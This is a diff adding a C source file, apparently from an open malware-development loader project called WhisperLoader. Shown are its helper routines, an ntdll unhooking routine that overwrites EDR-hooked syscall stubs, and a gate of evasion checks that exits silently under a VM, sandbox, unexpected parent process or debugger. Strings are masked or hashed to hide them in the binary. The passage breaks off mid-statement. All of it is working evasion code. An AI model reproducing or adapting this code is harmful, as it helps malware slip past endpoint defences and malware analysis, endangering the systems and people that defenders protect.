@@ -1,0 +1,812 @@
+// Copyright 2026 WhisperLoader contributors
+// WhisperLoader - Licensed under the Apache License, Version 2.0
+// https://github.com/Maldev-Academy/WhisperLoader
+
+#include "Common.h"
+#if defined(__GNUC__)
+#include <cpuid.h>                  // __cpuid_count: the hypervisor leaves (0x40000000+) that __get_cpuid() refuses
+#endif
+
+// ==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==
+// Local memory (no heap APIs): page-granular RW private memory, wiped on free.
+
+PVOID WlAllocLocal(IN SIZE_T cb)
+{
+    PVOID       p       = NULL;
+    SIZE_T      s       = (cb + 0xFFF) & ~(SIZE_T)0xFFF;
+    NTSTATUS    ntStatus;
+
+    INITIALIZE_SYSCALL(g_Syscalls.ntAllocateVirtualMemory);
+    ntStatus = (NTSTATUS)INVOKE_SYSCALL(NtCurrentProcess(), &p, 0, &s, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+    return NT_SUCCESS(ntStatus) ? p : NULL;              // private MEM_COMMIT memory is zero on first touch
+}
+
+VOID WlFreeLocal(IN PVOID p, IN SIZE_T cb)
+{
+    SIZE_T      s       = 0;
+
+    if (!p) return;
+
+    if (cb) WlSecureZero(p, cb);
+
+    INITIALIZE_SYSCALL(g_Syscalls.ntFreeVirtualMemory);
+    (VOID)INVOKE_SYSCALL(NtCurrentProcess(), &p, &s, MEM_RELEASE);
+}
+
+// ==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==
+// Randomness / delays / strings
+
+UINT32 WlRand32(VOID)
+{
+    unsigned int    u       = 0;
+    INT             i       = 0;
+
+    // RDRAND can transiently fail if the entropy source is busy; retry a bounded number of times
+    for (i = 0; i < 10; i++)
+    {
+        if (_rdrand32_step(&u)) return (UINT32)u;
+    }
+
+    return (UINT32)__rdtsc();
+}
+
+ULONG WlDelayMs(IN ULONG uMinMs, IN ULONG uMaxMs)
+{
+    LARGE_INTEGER   li      = { 0 };
+    ULONG           uMs     = uMinMs + (ULONG)(WlRand32() % (uMaxMs - uMinMs + 1));
+
+    li.QuadPart = -(LONGLONG)uMs * 10000LL;
+    INITIALIZE_SYSCALL(g_Syscalls.ntDelayExecution);
+    (VOID)INVOKE_SYSCALL(TRUE, &li);
+    return uMs;
+}
+
+//
+// --sleep-base: one sleep of base + 0..50 % (NtDelayExecution, RDRAND jitter: no Sleep import, no rand()/GetTickCount).
+// Called before target discovery, after every 16th TNC chunk and before the Flipper's protection flip.
+//
+ULONG WlSleepJitter(VOID)
+{
+#if WL_SLEEP_BASE_MS
+    return WlDelayMs(WL_SLEEP_BASE_MS, WL_SLEEP_BASE_MS + WL_SLEEP_BASE_MS / 2);
+#else
+    return 0;
+#endif
+}
+
+VOID WlInitUnicodeString(OUT PUNICODE_STRING us, IN PCWSTR pwsz)
+{
+    if (pwsz)
+    {
+        us->Length        = (USHORT)(wcslen(pwsz) * sizeof(WCHAR));
+        us->MaximumLength = (USHORT)(us->Length + sizeof(WCHAR));
+    }
+    else
+    {
+        us->Length        = 0;
+        us->MaximumLength = 0;
+    }
+
+    us->Buffer = (PWSTR)pwsz;
+}
+
+BOOL WlQueryBasicInfo(OUT PWL_SYSTEM_BASIC_INFORMATION pInfo)
+{
+    ULONG           uRet    = 0;
+    NTSTATUS        ntStatus;
+
+    INITIALIZE_SYSCALL(g_Syscalls.ntQuerySystemInformation);
+    ntStatus = (NTSTATUS)INVOKE_SYSCALL(SystemBasicInformation, pInfo, (ULONG_PTR)sizeof(*pInfo), &uRet);
+    return NT_SUCCESS(ntStatus) ? TRUE : FALSE;
+}
+
+//
+// NtQuerySystemInformation(SystemInformation) wrapper. Dry-run to size the buffer,
+// then grow it on STATUS_INFO_LENGTH_MISMATCH until the call succeeds.
+//
+BOOL RunNtQuerySystemInformation(OUT PVOID* ppSystemInformation, IN SYSTEM_INFORMATION_CLASS cls)
+{
+    PVOID       pBuffer     = NULL;
+    ULONG       uBufferSize = 0;
+    NTSTATUS    ntStatus    = STATUS_SUCCESS;
+    BOOL        bResult     = FALSE;
+
+    if (!ppSystemInformation)
+        return FALSE;
+
+    *ppSystemInformation = NULL;
+
+    INITIALIZE_SYSCALL(g_Syscalls.ntQuerySystemInformation);
+    ntStatus = (NTSTATUS)INVOKE_SYSCALL(cls, NULL, 0, &uBufferSize);
+    if (!NT_SUCCESS(ntStatus) && ntStatus != STATUS_INFO_LENGTH_MISMATCH)
+    {
+        DBG("[!] NtQuerySystemInformation Dry Run Failed With Error: 0x%.8X", (UINT)(ntStatus));
+        goto _END_OF_FUNC;
+    }
+
+    if (!(pBuffer = WlAllocLocal(uBufferSize)))
+    {
+        DBG("[!] WlAllocLocal Failed");
+        goto _END_OF_FUNC;
+    }
+
+    // Keep growing the buffer until it fits (the query refills it, nothing to copy)
+    while (TRUE)
+    {
+        INITIALIZE_SYSCALL(g_Syscalls.ntQuerySystemInformation);
+        ntStatus = (NTSTATUS)INVOKE_SYSCALL(cls, pBuffer, uBufferSize, &uBufferSize);
+        if (ntStatus != STATUS_INFO_LENGTH_MISMATCH)
+            break;
+
+        WlFreeLocal(pBuffer, 0);
+        uBufferSize *= 2;
+        if (!(pBuffer = WlAllocLocal(uBufferSize)))
+        {
+            DBG("[!] WlAllocLocal Failed");
+            goto _END_OF_FUNC;
+        }
+    }
+
+    if (!NT_SUCCESS(ntStatus))
+    {
+        DBG("[!] NtQuerySystemInformation Failed With Error: 0x%.8X", (UINT)(ntStatus));
+        goto _END_OF_FUNC;
+    }
+
+    *ppSystemInformation = pBuffer;
+    bResult = TRUE;
+
+_END_OF_FUNC:
+    if (!bResult && pBuffer)
+        WlFreeLocal(pBuffer, 0);
+    return bResult;
+}
+
+BOOL WlHashInList(const UINT32 *pHashes, UINT32 uCount, UINT32 uHash)
+{
+    UINT32 uIdx;
+
+    for (uIdx = 0; uIdx < uCount; uIdx++)
+    {
+        if (pHashes[uIdx] == uHash)
+            return TRUE;
+    }
+
+    return FALSE;
+}
+
+static WCHAR WlUpperW(IN WCHAR w)
+{
+    return (w >= L'a' && w <= L'z') ? (WCHAR)(w - 0x20) : w;
+}
+
+//
+// The PEB loader block hands out NT paths ("\Device\HarddiskVolumeN\..."). Resolve the device prefix
+// against the "\??\X:" symbolic links (X in C..Z) and rewrite it as a Win32 drive path. Any other path
+// is copied unchanged. FALSE when the result does not fit in cchMax WCHARs.
+//
+BOOL WlNtPathToDosPath(IN PCWSTR pwszPath, OUT PWSTR pwszDos, IN ULONG cchMax)
+{
+    WCHAR               wzLink[8]       = L"\\??\\C:";
+    WCHAR               wzTarget[MAX_PATH] = { 0 };
+    UNICODE_STRING      usLink          = { 0 };
+    UNICODE_STRING      usTarget        = { 0 };
+    OBJECT_ATTRIBUTES   oa              = { 0 };
+    HANDLE              hLink           = NULL;
+    NTSTATUS            ntStatus        = STATUS_SUCCESS;
+    ULONG               cchPath         = 0,
+                        cchTarget       = 0,
+                        i               = 0;
+
+    if (!pwszPath || !pwszDos || !cchMax)
+        return FALSE;
+
+    cchPath = (ULONG)wcslen(pwszPath);
+
+    for (i = L'C'; i <= L'Z'; i++)
+    {
+        wzLink[4]     = (WCHAR)i;
+        WlInitUnicodeString(&usLink, wzLink);
+        InitializeObjectAttributes(&oa, &usLink, OBJ_CASE_INSENSITIVE, NULL, NULL);
+
+        INITIALIZE_SYSCALL(g_Syscalls.ntOpenSymbolicLinkObject);
+        ntStatus = (NTSTATUS)INVOKE_SYSCALL(&hLink, (ULONG_PTR)SYMBOLIC_LINK_QUERY, &oa);
+        if (NT_SUCCESS(ntStatus))
+        {
+            usTarget.MaximumLength = sizeof(wzTarget);
+            usTarget.Buffer        = wzTarget;
+
+            INITIALIZE_SYSCALL(g_Syscalls.ntQuerySymbolicLinkObject);
+            ntStatus = (NTSTATUS)INVOKE_SYSCALL(hLink, &usTarget, NULL);
+
+            INITIALIZE_SYSCALL(g_Syscalls.ntClose);
+            (VOID)INVOKE_SYSCALL(hLink);
+
+            if (!NT_SUCCESS(ntStatus))
+                continue;
+
+            wzTarget[usTarget.Length / sizeof(WCHAR)] = L'\0';
+            cchTarget = usTarget.Length / sizeof(WCHAR);
+
+            // Prefix match, case-insensitive (device names are uppercase, the path may not be)
+            if (cchTarget == 0 || cchTarget > cchPath)
+                continue;
+
+            for (ULONG u = 0; u < cchTarget; u++)
+            {
+                if (WlUpperW(pwszPath[u]) != wzTarget[u])
+                    goto _NEXT_DRIVE;
+            }
+
+            if (cchPath - cchTarget + 3 > cchMax)
+                return FALSE;
+
+            pwszDos[0] = (WCHAR)i;
+            pwszDos[1] = L':';
+            memcpy(pwszDos + 2, pwszPath + cchTarget, (cchPath - cchTarget + 1) * sizeof(WCHAR));
+            return TRUE;
+        }
+
+_NEXT_DRIVE:;
+    }
+
+    // Not a drive-backed path: copy unchanged
+    if (cchPath + 1 > cchMax)
+        return FALSE;
+
+    memcpy(pwszDos, pwszPath, (cchPath + 1) * sizeof(WCHAR));
+    return TRUE;
+}
+
+// ==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==
+// --unhook-ntdll (FreshCopy): EDRs hook the ntdll.syscall stubs of every process. A second image of the on-disk
+// ntdll.dll is mapped (NtCreateFile -> NtCreateSection(SEC_IMAGE) -> NtMapViewOfSection) and its clean .text is copied
+// over the mapped one, then the view is released. The file is opened by the path the loader itself used (PEB loader
+// block), so no path literal exists. Runs before InitializeFunctionsGlobal: the six syscalls it needs are resolved
+// locally (Halo's Gate covers hooked stubs). The .text window is PAGE_READWRITE, never RWX. Fail-closed.
+
+BOOL WlFreshText(IN HMODULE hNtdll)
+{
+#if WL_UNHOOK_NTDLL
+    NT_SYSCALL              scFile           = { 0 },
+                            scSection        = { 0 },
+                            scMap            = { 0 },
+                            scUnmap          = { 0 },
+                            scProtect        = { 0 },
+                            scClose          = { 0 };
+    WCHAR                   wzPath[MAX_PATH] = { 0 };
+    UNICODE_STRING          usFile           = { 0 };
+    OBJECT_ATTRIBUTES       oa               = { 0 };
+    IO_STATUS_BLOCK         IoStatusBlock    = { 0 };
+    HANDLE                  hFile            = NULL,
+                            hSection         = NULL;
+    PVOID                   pFresh           = NULL,
+                            pRegion          = NULL;
+    SIZE_T                  cbView           = 0,
+                            cbRegion         = 0;
+    PIMAGE_NT_HEADERS       pNtHeaders       = NULL;
+    PIMAGE_SECTION_HEADER   pSection         = NULL;
+    ULONG                   uIndex           = 0,
+                            uOldProtect      = 0,
+                            uTmp             = 0;
+    BOOL                    bResult          = FALSE;
+    NTSTATUS                ntStatus;
+
+    if (!GetModuleInfoFromHandle(hNtdll, NULL, wzPath))
+    {
+        DBG("[!] Unhook: GetModuleInfoFromHandle Failed");
+        return FALSE;
+    }
+
+    if (!InitializeIndirectSyscall(WLH_NTCREATEFILE, &scFile) ||
+        !InitializeIndirectSyscall(WLH_NTCREATESECTION, &scSection) ||
+        !InitializeIndirectSyscall(WLH_NTMAPVIEWOFSECTION, &scMap) ||
+        !InitializeIndirectSyscall(WLH_NTUNMAPVIEWOFSECTION, &scUnmap) ||
+        !InitializeIndirectSyscall(WLH_NTPROTECTVIRTUALMEMORY, &scProtect) ||
+        !InitializeIndirectSyscall(WLH_NTCLOSE, &scClose))
+    {
+        DBG("[!] Unhook: Syscall Resolution Failed");
+        return FALSE;
+    }
+
+    WlInitUnicodeString(&usFile, wzPath);
+    InitializeObjectAttributes(&oa, &usFile, OBJ_CASE_INSENSITIVE, NULL, NULL);
+
+    INITIALIZE_SYSCALL(scFile);
+    ntStatus = (NTSTATUS)INVOKE_SYSCALL(&hFile, (ULONG_PTR)(FILE_READ_DATA | SYNCHRONIZE), &oa, &IoStatusBlock, NULL,
+                                        FILE_ATTRIBUTE_NORMAL, FILE_SHARE_READ, FILE_OPEN,
+                                        WL_FILE_NON_DIRECTORY_FILE | WL_FILE_SYNCHRONOUS_IO_NONALERT, NULL, 0);
+    if (!NT_SUCCESS(ntStatus))
+    {
+        DBG("[!] Unhook: NtCreateFile Failed With Error: 0x%.8X", (UINT)(ntStatus));
+        goto _END_OF_FUNC;
+    }
+
+    INITIALIZE_SYSCALL(scSection);
+    ntStatus = (NTSTATUS)INVOKE_SYSCALL(&hSection, (ULONG_PTR)WL_SECTION_MAP_READ, NULL, NULL, PAGE_READONLY, WL_SEC_IMAGE, hFile);
+
+    INITIALIZE_SYSCALL(scClose);
+    (VOID)INVOKE_SYSCALL(hFile);                           // the section keeps the file referenced
+    hFile = NULL;
+
+    if (!NT_SUCCESS(ntStatus))
+    {
+        DBG("[!] Unhook: NtCreateSection Failed With Error: 0x%.8X", (UINT)(ntStatus));
+        goto _END_OF_FUNC;
+    }
+
+    INITIALIZE_SYSCALL(scMap);
+    ntStatus = (NTSTATUS)INVOKE_SYSCALL(hSection, NtCurrentProcess(), &pFresh, (ULONG_PTR)0, (SIZE_T)0, NULL, &cbView,
+                                        (ULONG_PTR)WL_VIEW_SHARE, (ULONG_PTR)0, PAGE_READONLY);
+
+    INITIALIZE_SYSCALL(scClose);
+    (VOID)INVOKE_SYSCALL(hSection);
+    hSection = NULL;
+
+    if (!NT_SUCCESS(ntStatus) || !pFresh)
+    {
+        DBG("[!] Unhook: NtMapViewOfSection Failed With Error: 0x%.8X", (UINT)(ntStatus));
+        pFresh = NULL;
+        goto _END_OF_FUNC;
+    }
+
+    // Same file, same section layout: take .text from the headers of the fresh copy and apply it to the live image
+    pNtHeaders = (PIMAGE_NT_HEADERS)((PBYTE)pFresh + ((PIMAGE_DOS_HEADER)pFresh)->e_lfanew);
+    pSection   = IMAGE_FIRST_SECTION(pNtHeaders);
+
+    for (uIndex = 0; uIndex < pNtHeaders->FileHeader.NumberOfSections; uIndex++)
+    {
+        if (*(ULONG *)pSection[uIndex].Name != WL_SEC_TEXT_NAME)
+            continue;
+
+        pRegion  = (PBYTE)hNtdll + pSection[uIndex].VirtualAddress;
+        cbRegion = pSection[uIndex].Misc.VirtualSize;
+        break;
+    }
+
+    if (!pRegion || !cbRegion)
+    {
+        DBG("[!] Unhook: .text Section Not Found");
+        goto _END_OF_FUNC;
+    }
+
+    INITIALIZE_SYSCALL(scProtect);
+    ntStatus = (NTSTATUS)INVOKE_SYSCALL(NtCurrentProcess(), &pRegion, &cbRegion, PAGE_READWRITE, &uOldProtect);
+    if (!NT_SUCCESS(ntStatus))
+    {
+        DBG("[!] Unhook: NtProtectVirtualMemory Failed With Error: 0x%.8X", (UINT)(ntStatus));
+        goto _END_OF_FUNC;
+    }
+
+    memcpy(pRegion, (PBYTE)pFresh + (SIZE_T)((PBYTE)pRegion - (PBYTE)hNtdll), cbRegion);
+
+    INITIALIZE_SYSCALL(scProtect);
+    ntStatus = (NTSTATUS)INVOKE_SYSCALL(NtCurrentProcess(), &pRegion, &cbRegion, uOldProtect, &uTmp);
+    if (!NT_SUCCESS(ntStatus))
+    {
+        DBG("[!] Unhook: Protection Restore Failed With Error: 0x%.8X", (UINT)(ntStatus));
+        goto _END_OF_FUNC;
+    }
+
+    DBG("[+] Unhook: Fresh .text Restored (%lu bytes, protection 0x%X)", (ULONG)cbRegion, (UINT)(uOldProtect));
+    bResult = TRUE;
+
+_END_OF_FUNC:
+    if (pFresh)
+    {
+        INITIALIZE_SYSCALL(scUnmap);                       // mandatory: the view is a second ntdll image otherwise
+        (VOID)INVOKE_SYSCALL(NtCurrentProcess(), pFresh);
+    }
+    if (hSection)
+    {
+        INITIALIZE_SYSCALL(scClose);
+        (VOID)INVOKE_SYSCALL(hSection);
+    }
+    if (hFile)
+    {
+        INITIALIZE_SYSCALL(scClose);
+        (VOID)INVOKE_SYSCALL(hFile);
+    }
+    return bResult;
+#else
+    (void)hNtdll;
+    return FALSE;
+#endif
+}
+
+// ==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==
+// The global rule: one function evaluated before anything else; any failed
+// check exits silently with code 0. Each block is compiled only when its Generated.h switch is non-zero.
+
+#if WL_SLEEP_MS_MAX || WL_NOTBEFORE_FT || WL_KILLDATE_FT || WL_SANDBOX_CHECKS
+static BOOL WlQueryTimeOfDay(OUT PWL_SYSTEM_TIMEOFDAY_INFORMATION pInfo)
+{
+    ULONG           uRet    = 0;
+    NTSTATUS        ntStatus;
+
+    INITIALIZE_SYSCALL(g_Syscalls.ntQuerySystemInformation);
+    ntStatus = (NTSTATUS)INVOKE_SYSCALL(SystemTimeOfDayInformation, pInfo, (ULONG_PTR)sizeof(*pInfo), &uRet);
+    return NT_SUCCESS(ntStatus) ? TRUE : FALSE;
+}
+#endif
+
+#if WL_NO_VM
+static VOID WlCpuid(IN UINT32 uLeaf, OUT UINT32 r[4])
+{
+#if defined(_MSC_VER)
+    __cpuidex((INT *)r, (INT)uLeaf, 0);                    // <intrin.h>: EAX EBX ECX EDX
+#else
+    UINT32      a, b, c, d;                                 // the macro wants plain lvalues
+    __cpuid_count(uLeaf, 0, a, b, c, d);
+    r[0] = a;
+    r[1] = b;
+    r[2] = c;
+    r[3] = d;
+#endif
+}
+
+//
+// CPUID: hypervisor present bit (leaf 1, ECX bit 31) and the hypervisor vendor string (leaf 0x40000000, EBX ECX EDX).
+// The vendor is compared through its CRC, so no vendor name exists in the binary.
+//
+static BOOL WlIsVmCpuid(VOID)
+{
+    UINT32  r[4]   = { 0 };
+    UCHAR   Hv[12] = { 0 };
+
+    WlCpuid(1, r);
+    if (!(r[2] & 0x80000000u))                             // reserved, zero on bare metal
+        return FALSE;
+
+    WlCpuid(0x40000000, r);
+    memcpy(Hv, &r[1], sizeof(Hv));
+    return WlHashInList(WL_HV_VENDOR_HASHES, WL_HV_VENDOR_COUNT, WlCrc32b(Hv, sizeof(Hv))) ? TRUE : FALSE;
+}
+#endif
+
+#if WL_ANTI_PARENT
+//
+// Parent process check: InheritedFromUniqueProcessId -> that process' image name in the system process list
+// -> hash against the expected launchers (WL_PARENT_HASHES). Unknown parent, exited parent, any other
+// image: fail closed.
+//
+static BOOL WlCheckParent(VOID)
+{
+    PROCESS_BASIC_INFORMATION   Pbi             = { 0 };
+    PVOID                       pInfo           = NULL;
+    PSYSTEM_PROCESS_INFORMATION pProc           = NULL;
+    HANDLE                      hParent         = NULL;
+    WCHAR                       wzName[64]      = { 0 };
+    USHORT                      cchName         = 0;
+    NTSTATUS                    ntStatus;
+    BOOL                        bResult         = FALSE;
+
+    INITIALIZE_SYSCALL(g_Syscalls.ntQueryInformationProcess);
+    ntStatus = (NTSTATUS)INVOKE_SYSCALL(NtCurrentProcess(), (ULONG_PTR)ProcessBasicInformation, &Pbi, (ULONG_PTR)sizeof(Pbi), NULL);
+    if (!NT_SUCCESS(ntStatus))
+    {
+        DBG("[!] NtQueryInformationProcess Failed With Error: 0x%.8X", (UINT)(ntStatus));
+        return FALSE;
+    }
+
+    hParent = Pbi.InheritedFromUniqueProcessId;
+    if (!hParent || !RunNtQuerySystemInformation(&pInfo, SystemProcessInformation))
+        goto _END_OF_FUNC;
+
+    pProc = (PSYSTEM_PROCESS_INFORMATION)pInfo;
+    while (TRUE)
+    {
+        // ImageName is the bare exe name, counted, not necessarily NUL-terminated: copy it out before hashing
+        if (pProc->UniqueProcessId == hParent && pProc->ImageName.Buffer && pProc->ImageName.Length)
+        {
+            cchName = pProc->ImageName.Length / sizeof(WCHAR);
+            if (cchName >= ARRAYSIZE(wzName)) cchName = ARRAYSIZE(wzName) - 1;
+
+            memcpy(wzName, pProc->ImageName.Buffer, cchName * sizeof(WCHAR));
+            wzName[cchName] = L'\0';
+            bResult = WlHashInList(WL_PARENT_HASHES, WL_PARENT_COUNT, HashIStringW(wzName)) ? TRUE : FALSE;
+            break;
+        }
+
+        if (!pProc->NextEntryOffset)
+            break;
+
+        pProc = (PSYSTEM_PROCESS_INFORMATION)((PBYTE)pProc + pProc->NextEntryOffset);
+    }
+
+_END_OF_FUNC:
+    if (pInfo) WlFreeLocal(pInfo, 0);
+    return bResult;
+}
+#endif
+
+BOOL WlGlobalRule(VOID)
+{
+    // 0. Optional clock check (--sleep): a sleep that barely moved means the delay was hooked/accelerated (sandbox)
+#if WL_SLEEP_MS_MAX
+    {
+        WL_SYSTEM_TIMEOFDAY_INFORMATION Tdi = { 0 };
+        ULONGLONG                       ullT0 = 0, ullT1 = 0;
+        ULONG                           uMs  = 0;
+
+        if (WlQueryTimeOfDay(&Tdi)) ullT0 = (ULONGLONG)Tdi.CurrentTime.QuadPart;
+        uMs = WlDelayMs(WL_SLEEP_MS_MIN, WL_SLEEP_MS_MAX);
+        if (WlQueryTimeOfDay(&Tdi)) ullT1 = (ULONGLONG)Tdi.CurrentTime.QuadPart;
+
+        // shortcut: sub-100 ms sleeps sit below the system-clock update granularity, so only longer ones are checked
+        if (ullT1 && uMs >= 100 && (ullT1 - ullT0) < (ULONGLONG)uMs * 3 / 4 * 10000)
+        {
+            DBG("[!] Rule Failed: Sleep Accelerated");
+            return FALSE;
+        }
+    }
+#endif
+
+    // 1. Virtual machine: CPUID hypervisor vendor, then VM vendor strings in the SMBIOS tables
+#if WL_NO_VM
+    if (WlIsVmCpuid())
+    {
+        DBG("[!] Rule Failed: Hypervisor (CPUID)");
+        return FALSE;
+    }
+
+    {
+        UCHAR                                   szVendors[WL_VM_VENDOR_BYTES];     // decoded, NUL separated
+        PWL_SYSTEM_FIRMWARE_TABLE_INFORMATION   pFw = WlAllocLocal(0x10000 + 16);
+        NTSTATUS                                ntStatus;
+        ULONG                                   uRet;
+        BOOL                                    bVm  = FALSE;
+        PUCHAR                                  p    = szVendors;
+
+        if (pFw)
+        {
+            pFw->ProviderSignature   = WL_FIRMWARE_PROVIDER_RSMB;
+            pFw->Action              = WL_FIRMWARE_TABLE_GET;
+            pFw->TableBufferLength   = 0x10000;
+
+            INITIALIZE_SYSCALL(g_Syscalls.ntQuerySystemInformation);
+            ntStatus = (NTSTATUS)INVOKE_SYSCALL(SystemFirmwareTableInformation, pFw, 0x10010, &uRet);
+            if (NT_SUCCESS(ntStatus))
+            {
+                WlXorMask(szVendors, g_WlVmVendors, sizeof(szVendors), WL_STR_MASK);
+                while (*p && !bVm)
+                {
+                    SIZE_T cb = strlen((const char *)p);
+                    bVm = WlContainsI(pFw->TableBuffer, pFw->TableBufferLength, p, cb) ? TRUE : FALSE;
+                    p += cb + 1;
+                }
+                WlSecureZero(szVendors, sizeof(szVendors));
+            }
+
+            WlFreeLocal(pFw, 0);
+
+            if (bVm)
+            {
+                DBG("[!] Rule Failed: VM Vendor String");
+                return FALSE;
+            }
+        }
+    }
+#endif
+
+    // 2. Parent process must be an expected launcher
+#if WL_ANTI_PARENT
+    if (!WlCheckParent())
+    {
+        DBG("[!] Rule Failed: Parent Process");
+        return FALSE;
+    }
+#endif
+
+    // 3. Sandbox / analysis environment checks
+#if WL_SANDBOX_CHECKS
+    {
+        DWORD                                       dw              = 0;
+        HANDLE                                      hDbgObject      = NULL;
+        NTSTATUS                                    ntStatus;
+        ULONG                                       uRet;
+        WL_ALIGN(16) CONTEXT                       Ctx             = { 0 };
+        WL_SYSTEM_KERNEL_DEBUGGER_INFORMATION       Kd              = { 0 };
+        WL_SYSTEM_TIMEOFDAY_INFORMATION             Tdi             = { 0 };
+        WL_SYSTEM_BASIC_INFORMATION                 BasicInfo       = { 0 };
+        IO_STATUS_BLOCK                             IoStatusBlock   = { 0 };
+        WL_FILE_FS_SIZE_INFORMATION                 FsSize          = { 0 };
+        UNICODE_STRING                              usDir           = { 0 };
+        OBJECT_ATTRIBUTES                           oa              = { 0 };
+        HANDLE                                      hDir            = NULL;
+        PVOID                                       pInfo           = NULL;
+        PSYSTEM_PROCESS_INFORMATION                 pProc           = NULL;
+        ULONG                                       uProcessCount   = 0;
+        PWSTR                                       pwszEnv         = NtCurrentPeb()->ProcessParameters->Environment;
+
+        // a. Hide this thread from debuggers (result ignored: the call only fails when there is nothing to hide from)
+        INITIALIZE_SYSCALL(g_Syscalls.ntSetInformationThread);
+        (VOID)INVOKE_SYSCALL(NtCurrentThread(), (ULONG_PTR)ThreadHideFromDebugger, NULL, 0);
+
+        // b. PEB.BeingDebugged
+        if (NtCurrentPeb()->BeingDebugged)
+        {
+            DBG("[!] Rule Failed: PEB.BeingDebugged");
+            return FALSE;
+        }
+
+        // c. ProcessDebugPort
+        INITIALIZE_SYSCALL(g_Syscalls.ntQueryInformationProcess);
+        ntStatus = (NTSTATUS)INVOKE_SYSCALL(NtCurrentProcess(), (ULONG_PTR)ProcessDebugPort, &dw, sizeof(dw), NULL);
+        if (NT_SUCCESS(ntStatus) && dw != 0)
+        {
+            DBG("[!] Rule Failed: ProcessDebugPort");
+            return FALSE;
+        }
+
+        // d. ProcessDebugObjectHandle: STATUS_PORT_NOT_SET = no debugger, a handle = debugger (close it), anything else = fail closed
+        INITIALIZE_SYSCALL(g_Syscalls.ntQueryInformationProcess);
+        ntStatus = (NTSTATUS)INVOKE_SYSCALL(NtCurrentProcess(), (ULONG_PTR)ProcessDebugObjectHandle, &hDbgObject, sizeof(hDbgObject), NULL);
+        if (ntStatus != WL_STATUS_PORT_NOT_SET)
+        {
+            if (NT_SUCCESS(ntStatus) && hDbgObject)
+            {
+                INITIALIZE_SYSCALL(g_Syscalls.ntClose);
+                (VOID)INVOKE_SYSCALL(hDbgObject);
+            }
+            DBG("[!] Rule Failed: ProcessDebugObjectHandle");
+            return FALSE;
+        }
+
+        // e. ProcessDebugFlags: NoDebugInherit (bit 0) clear = debugged
+        dw = 0;
+        INITIALIZE_SYSCALL(g_Syscalls.ntQueryInformationProcess);
+        ntStatus = (NTSTATUS)INVOKE_SYSCALL(NtCurrentProcess(), (ULONG_PTR)ProcessDebugFlags, &dw, sizeof(dw), NULL);
+        if (!NT_SUCCESS(ntStatus) || !(dw & 1))
+        {
+            DBG("[!] Rule Failed: ProcessDebugFlags");
+            return FALSE;
+        }
+
+        // f. Hardware breakpoints
+        Ctx.ContextFlags = CONTEXT_DEBUG_REGISTERS;
+        INITIALIZE_SYSCALL(g_Syscalls.ntGetContextThread);
+        ntStatus = (NTSTATUS)INVOKE_SYSCALL(NtCurrentThread(), &Ctx);
+        if (NT_SUCCESS(ntStatus) && (Ctx.Dr0 | Ctx.Dr1 | Ctx.Dr2 | Ctx.Dr3 | Ctx.Dr7))
+        {
+            DBG("[!] Rule Failed: Hardware Breakpoints");
+            return FALSE;
+        }
+
+        // g. Kernel debugger
+        INITIALIZE_SYSCALL(g_Syscalls.ntQuerySystemInformation);
+        ntStatus = (NTSTATUS)INVOKE_SYSCALL(SystemKernelDebuggerInformation, &Kd, (ULONG_PTR)sizeof(Kd), &uRet);
+        if (NT_SUCCESS(ntStatus) && (Kd.KernelDebuggerEnabled || !Kd.KernelDebuggerNotPresent))
+        {
+            DBG("[!] Rule Failed: Kernel Debugger");
+            return FALSE;
+        }
+
+        // h. Uptime floor
+        if (WlQueryTimeOfDay(&Tdi) &&
+            (ULONGLONG)(Tdi.CurrentTime.QuadPart - Tdi.BootTime.QuadPart) < (ULONGLONG)WL_MIN_UPTIME_MIN * 60 * 10000000ULL)
+        {
+            DBG("[!] Rule Failed: Uptime");
+            return FALSE;
+        }
+
+        // i. Physical memory floor (with the processor count)
+        if (WlQueryBasicInfo(&BasicInfo))
+        {
+            if (BasicInfo.NumberOfProcessors < WL_MIN_CPUS ||
+                (ULONGLONG)BasicInfo.NumberOfPhysicalPages * BasicInfo.PageSize < ((ULONGLONG)WL_MIN_RAM_GB << 30))
+            {
+                DBG("[!] Rule Failed: CPU/RAM");
+                return FALSE;
+            }
+        }
+
+        // j. Process count floor
+        if (RunNtQuerySystemInformation(&pInfo, SystemProcessInformation))
+        {
+            pProc = (PSYSTEM_PROCESS_INFORMATION)pInfo;
+            while (TRUE)
+            {
+                uProcessCount++;
+                if (!pProc->NextEntryOffset) break;
+                pProc = (PSYSTEM_PROCESS_INFORMATION)((PBYTE)pProc + pProc->NextEntryOffset);
+            }
+            WlFreeLocal(pInfo, 0);
+
+            if (uProcessCount < WL_MIN_PROCESS_COUNT)
+            {
+                DBG("[!] Rule Failed: Process Count");
+                return FALSE;
+            }
+        }
+
+        // k. Total size of C: (skipped when the volume cannot be queried)
+        WlInitUnicodeString(&usDir, L"\\??\\C:\\");
+        InitializeObjectAttributes(&oa, &usDir, OBJ_CASE_INSENSITIVE, NULL, NULL);
+
+        INITIALIZE_SYSCALL(g_Syscalls.ntOpenFile);
+        ntStatus = (NTSTATUS)INVOKE_SYSCALL(&hDir, FILE_READ_ATTRIBUTES | SYNCHRONIZE, &oa, &IoStatusBlock,
+                                            FILE_SHARE_READ | FILE_SHARE_WRITE | FILE_SHARE_DELETE,
+                                            FILE_DIRECTORY_FILE | WL_FILE_SYNCHRONOUS_IO_NONALERT);
+        if (NT_SUCCESS(ntStatus))
+        {
+            INITIALIZE_SYSCALL(g_Syscalls.ntQueryVolumeInformationFile);
+            ntStatus = (NTSTATUS)INVOKE_SYSCALL(hDir, &IoStatusBlock, &FsSize, sizeof(FsSize), 7 /* FileFsSizeInformation */);
+
+            INITIALIZE_SYSCALL(g_Syscalls.ntClose);
+            (VOID)INVOKE_SYSCALL(hDir);
+
+            if (NT_SUCCESS(ntStatus) &&
